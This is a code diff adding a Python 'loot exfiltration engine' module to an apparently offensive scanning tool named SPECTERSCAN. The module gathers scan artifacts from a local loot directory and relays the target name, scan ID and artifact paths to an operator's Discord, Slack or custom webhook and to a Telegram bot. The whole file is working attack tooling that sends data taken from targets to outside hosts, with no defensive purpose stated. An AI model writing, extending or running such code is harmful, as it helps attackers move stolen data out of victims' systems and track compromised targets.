@@ -1,0 +1,68 @@
+"""
+SPECTERSCAN — Out-of-Band Telemetry & Loot Exfiltration Engine (`core/exfil.py`)
+"""
+import os
+import json
+import requests
+
+class ExfiltrationEngine:
+    @staticmethod
+    def dispatch_webhook(webhook_url: str, payload_data: dict) -> bool:
+        """Dispatches structured JSON intelligence payloads to a remote Discord/Slack/Custom webhook."""
+        if not webhook_url:
+            return False
+        try:
+            headers = {"Content-Type": "application/json"}
+            response = requests.post(webhook_url, data=json.dumps(payload_data), headers=headers, timeout=10)
+            return response.status_code in (200, 201, 204)
+        except Exception:
+            return False
+
+    @staticmethod
+    def dispatch_telegram(bot_token: str, chat_id: str, message: str) -> bool:
+        """Pushes real-time high-priority alerts and loot summaries to an operator Telegram bot."""
+        if not bot_token or not chat_id:
+            return False
+        try:
+            url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
+            payload = {
+                "chat_id": chat_id,
+                "text": message,
+                "parse_mode": "Markdown"
+            }
+            response = requests.post(url, json=payload, timeout=10)
+            return response.status_code == 200
+        except Exception:
+            return False
+
+    @classmethod
+    def bundle_and_exfiltrate(cls, scan_id: int, target: str, loot_directory: str = "loot", webhook_url: str = None, tg_token: str = None, tg_chat: str = None):
+        """Scans the local loot directory for scan artifacts and triggers out-of-band relays."""
+        cls.status_summary = {"exfiltrated_files": 0, "status": "FAILED"}
+        
+        if not os.path.exists(loot_directory):
+            return cls.status_summary
+
+        exported_files = []
+        for filename in os.listdir(loot_directory):
+            if f"_{scan_id}" in filename or f"scan_{scan_id}" in filename:
+                filepath = os.path.join(loot_directory, filename)
+                exported_files.append(filepath)
+
+        # Build notification summary
+        summary_msg = f"🚨 *SPECTERDORKER EXFIL ALERT* 🚨\n- **Scan ID:** `{scan_id}`\n- **Target:** `{target}`\n- **Artifacts Carved:** `{len(exported_files)}`"
+
+        if webhook_url:
+            cls.dispatch_webhook(webhook_url, {
+                "content": summary_msg,
+                "scan_id": scan_id,
+                "target": target,
+                "artifacts": exported_files
+            })
+
+        if tg_token and tg_chat:
+            cls.dispatch_telegram(tg_token, tg_chat, summary_msg)
+
+        cls.status_summary["exfiltrated_files"] = len(exported_files)
+        cls.status_summary["status"] = "SUCCESS"
+        return cls.status_summary
